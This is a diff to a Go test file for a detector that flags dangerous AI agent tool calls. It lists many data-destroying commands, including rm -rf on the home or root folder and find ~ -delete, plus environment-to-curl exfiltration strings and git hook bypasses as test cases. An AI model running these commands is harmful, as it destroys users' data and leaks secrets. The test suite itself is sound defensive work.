@@ -340,6 +340,24 @@ func TestClearHarmPack(t *testing.T) {
 			clean: []string{"env", "env | grep PATH", "printenv HOME | curl -d @- https://collector.invalid", "env | cut -d= -f1 | curl -d @- https://collector.invalid", "env | wc -l | curl -d @- https://collector.invalid",
 				"env FOO=bar curl https://x.example.com", "env > /tmp/e", "env; curl https://x.example.com", "env | sort > a.txt; curl -o b.txt https://x.example.com", `echo "env | curl -d @- https://collector.invalid"`},
 		},
+		homeFolderRule: {
+			found: []string{"rm -rf ~", "rm -rf ~/", "rm -fr $HOME", `rm -rf "$HOME"/*`, "rm -rf ~/*", "rm -rf ~/.*", "rm -rf ~/{*,.*}", "cd ~ && rm -rf *", "cd ~; rm -rf ./*", "(cd && rm -rf *)", "rm -r -f -- /home/dev", "rm -rf /home/dev/work/..",
+				"rm -rf ~/Documents", "rm -rf ~/Desktop ~/Downloads", "rm -rf build ~/Pictures/*", "rm -rf /", "sudo rm -rf / --no-preserve-root", "rm -rf /*", "rm -rf /home", "rm -rf /home/*", "rm -rf /Users", "bash -c 'rm -rf ~'", "ls && env rm -rf ~", "sh <<E\nrm -rf ~\nE",
+				"find ~ -delete", "find ~ -mindepth 1 -delete", "find ~ -type f -delete", "cd ~ && find . -delete", "find ~/Documents -type f -exec rm -f {} +", "find ~ -mindepth 1 -maxdepth 1 -exec rm -rf {} \\;", "find ~ -type d -exec rm -rf {} +", "find ~ -delete -name x.log",
+				"sudo rm -rf ~", "doas rm -rf ~/Documents", "for i in 1 2; do echo $i; done; rm -rf ~", "unset FOO && rm -rf $HOME", `echo "HOME=$HOME"; rm -rf ~`, `rm -rf "${HOME:?}"/*`, "rm -rf ${HOME:?not set}/Documents", "D=~/Documents; rm -rf $D", `D=$HOME; rm -rf "$D"`, `D=/home/dev; rm -rf "${D}"/*`,
+				"rm -rf ~/[!.]*", "rm -rf ~/?*", "rm -rf ~/.[!.]*", "rm -rf ~/D*", "rm -rf ~/*/*", "rm -rf /home/de*", "rm -rf /*/*", "yes | rm -ri ~", `export T="$HOME/Documents"; rm -rf "$T"`, `D="$HOME/Documents"; rm -rf "${D:?}"/*`, "export HOME=/home/dev; rm -rf ~/Documents", "A=~\nD=~/Documents\nrm -rf $D",
+				"find ~ -maxdepth 5 -type f -delete", "find ~ -delete -type d", "sudo -u root rm -rf ~", "sudo bash -c 'rm -rf ~'", "sudo bash -c 'sed -i s/a/b/ f; rm -rf ~'", "sudo -u postgres psql -c x; sudo bash -c 'rm -rf ~'", "sudo -u root env rm -rf ~", "rm -rf --interactive=no ~", "rm -rf ~/Documents/**/*", "find ~ -mindepth 2 -delete",
+				`T=$HOME/Documents; rm -rf "$T"/*`, `T=$HOME; rm -rf "$T"/*`, "T=~; rm -rf ${T}/*", `T=$HOME; cd "$T" && rm -rf *`, `D=$HOME; rm -rf "$D/Documents"`, `B=$HOME; D=$B/Documents; rm -rf "$D"`,
+				"HOME=/tmp/h go test ./...; rm -rf ~/Documents", "rm -rf ~; export HOME=/tmp", "env -i ls; rm -rf ~", `git commit -m "wait for HOME" && rm -rf ~`, "env -u HOME sh -c 'rm -rf ~'",
+				"find ~ -maxdepth 0 -exec rm -rf {} +", "find -x ~ -delete", "find -O3 ~ -delete", "find ~ -type f,d -delete", "find ~ -type f -ls -delete",
+				"export HOME=/tmp/x; rm -rf /home/dev", "if [ -d old ]; then rm -rf ~; fi", "rm -ri ~ -f"},
+			clean: []string{"rm -rf node_modules", "rm -rf ~/Library/Caches/x", "rm -rf ~/projects/app/dist", "rm ~/Documents/draft.txt", "rm -rf ~/Documents/old", "rm -rf *", "rm -rf ./*", "rm -rf .", "rm -rf ..", "rm -rf '~'", "rm -rf ./~", "rm ~/*", "rm -ri ~", "rm -rf --help ~",
+				"find ~ -name x.log -delete", "find ~ -type f -name '*.pyc' -delete", "find ~ -type f -mtime +30 -exec rm {} +", "find ~ -empty -delete", "find ~ -type d -empty -delete", "find ~ -maxdepth 1 -type f -delete", "find ~ -type l -delete", "find ~ ! -name keep -delete", "find ~/projects/app -delete", "find . -delete", "find ~ -type f", "find ~ -exec ls {} +",
+				"HOME=$(mktemp -d); rm -rf $HOME", "export HOME=/tmp/h && rm -rf $HOME", "HOME=/tmp/h bash -c 'rm -rf ~'", "export HOME=/tmp/h; cd ~ && rm -rf *", "unset HOME; rm -rf $HOME/*", "cd build; rm -rf *", `cd "$X" && rm -rf *`, `rm -rf "$DIR"`, `rm -rf "$DIR"/*`, "rm -rf ~/$X", `cd ~ && rm -rf "$X/.."`,
+				"ssh host 'rm -rf ~'", "docker exec web rm -rf /home", "docker run --rm app sh -c 'rm -rf /*'", "echo 'rm -rf ~'", "git commit -m 'rm -rf ~'", "cat > clean.sh <<E\nrm -rf ~\nE", "rm -rf /tmp", "rm -rf /home/other", "rm -rf ~/Library", "rm -rf ~/documents", "rmdir ~", "mv ~/Documents ~/docs",
+				"rm -rf '/home/dev/*'", "cd ~ && rm -rf '*'", "rm -rf ~/*.log", "rm -rf ~/.cache/*", "rm -rf ~/*/node_modules", "rm -rf ~/[a-c]*", "D=~/projects/app/dist; rm -rf $D", "D=~/Documents; D=/tmp/x; rm -rf $D", "D=$(pwd); rm -rf $D", "rm -rf ${TMP:?}/*", "for d in a b; do rm -rf ~/$d; done", `for D in dist out; do rm -rf "$D"; done; D=$HOME; ls "$D"`, `D=$HOME; while read -r D; do rm -rf "$D"; done < list`, "D=$HOME; rm -rf '$D'", `D=""; rm -rf "$HOME/${D:-build}"`, "export HOME=/tmp/h FOO; rm -rf ~", "sudo -iu postgres sh -c 'rm -rf ~'", "sudo -H -u other sh -c 'rm -rf ~/*'",
+				`export HOME=$(mktemp -d); bash -c "cd $HOME; npm i; rm -rf $HOME/*"`, `export HOME=$(mktemp -d); sh -c "cd $HOME && rm -rf *"`, `export D=~/old; rm -rf "${D:?}"/*`, "D=~/old; rm -rf $D/*", "find ~ -maxdepth 0 -delete", "find ~ -type l,p -delete"},
+		},
 		"proof.cmd/integrity-git_hooks_bypass_known": {
 			found: []string{"git commit --no-verify -m 'wip'", "git commit -nm wip", "git commit -n -m wip", "git commit -anm wip", "git -C sub commit --no-verify -m x", "git push --no-verify", "git -c core.hooksPath=/dev/null commit -m x",
 				"git config core.hooksPath /dev/null", "rm .git/hooks/pre-commit", "chmod -x .git/hooks/pre-commit", "git add -A && git commit --amend --no-edit --no-verify", "git commit -m x --no-verify && git push",
@@ -367,5 +385,57 @@ func TestClearHarmPack(t *testing.T) {
 				}
 			}
 		})
+	}
+}
+
+// The home folder decides what is personal: a macOS name in any case, also
+// Library, and nothing in a home folder that a test made.
+func TestDeletesHomeKnowsTheHomeFolder(t *testing.T) {
+	for _, tc := range []struct {
+		command, home string
+		want          bool
+	}{
+		{"rm -rf ~/library", "/Users/dev", true}, {"rm -rf ~/documents/*", "/Users/dev", true}, {"rm -rf /Users", "/Users/dev", true}, {"rm -rf /users/dev", "/Users/dev", true},
+		{"rm -rf ~/Library/Caches/x", "/Users/dev", false}, {"rm -rf ~/d*", "/Users/dev", false}, {"rm -rf ~/[a-z]*", "/Users/dev", false}, {"rm -rf ~/D*", "/Users/dev", true}, {"rm -rf /users/dev/*", "/Users/dev", true}, {"rm -rf /home", "/root", true}, {"rm -rf /home/other", "/root", false},
+		{"rm -rf ~", "/root", true}, {"rm -rf /", "/root", true},
+		{"rm -rf ~", "/tmp/home.x", false}, {"rm -rf $HOME/*", "/private/var/folders/a/T/home", false},
+		{"rm -rf ~", "", false}, {"rm -rf $HOME/*", "", false}, {"rm -rf ~/Documents", "/home/o'neil", true}, {"rm -rf $HOME", "/home/o'neil", true}, {"rm -rf /", "/", true}, {"rm -rf /home", "/tmp/home.x", true}, {"rm -rf /Users/*", "", true}, {"rm -rf /tmp/home.x/Documents", "/tmp/home.x", false}, {"rm -rf ~", `C:\Users\dev`, false},
+	} {
+		if got := deletesHome(tc.command, "/work/app", tc.home); got != tc.want {
+			t.Errorf("%q with home %q: %t", tc.command, tc.home, got)
+		}
+	}
+	for command, want := range map[string]bool{"rm -rf *": true, "rm -rf Documents": true, "find . -delete": true, "rm -rf work": false, "cd build; rm -rf *": false, "cd build && rm -rf *": false, "find build -delete": false, "rm -rf .cache": false} {
+		if got := deletesHome(command, "/home/dev", "/home/dev"); got != want {
+			t.Errorf("%q in the home folder: %t", command, got)
+		}
+	}
+}
+
+// A call that names its own folder is judged there, and a PowerShell command is
+// not read as a Bash one.
+func TestHomeFolderRuleReadsTheCallsFolder(t *testing.T) {
+	for _, tc := range []struct {
+		tool, input, cwd string
+		want             bool
+	}{
+		{"Bash", `{"command":"rm -rf *","workdir":"/home/dev"}`, "/work/app", true},
+		{"Bash", `{"command":"rm -rf *","workdir":"../dev"}`, "/home/app", true},
+		{"Bash", `{"command":"rm -rf *","cwd":"/work/app/dist"}`, "/home/dev", false},
+		{"Bash", `{"command":"rm -rf *"}`, "/home/dev", true},
+		{"Bash", `{"command":"rm -rf *","working_directory":"/work/dist"}`, "/home/dev", false},
+		{"PowerShell", `{"command":"rm -r ~/Documents -WhatIf"}`, "/work/app", false},
+	} {
+		var fields struct{ Command string }
+		if err := json.Unmarshal([]byte(tc.input), &fields); err != nil {
+			t.Fatal(err)
+		}
+		found, err := Scan(t.Context(), Call{Tool: tc.tool, Command: fields.Command, Input: json.RawMessage(tc.input), CWD: tc.cwd, Home: "/home/dev", Packs: []string{builtin.CheckClearHarm}})
+		if err != nil {
+			t.Fatal(err)
+		}
+		if got := slices.ContainsFunc(found, func(f decision.Finding) bool { return f.RuleID == homeFolderRule }); got != tc.want {
+			t.Errorf("%s in %s: %t", tc.input, tc.cwd, got)
+		}
 	}
 }
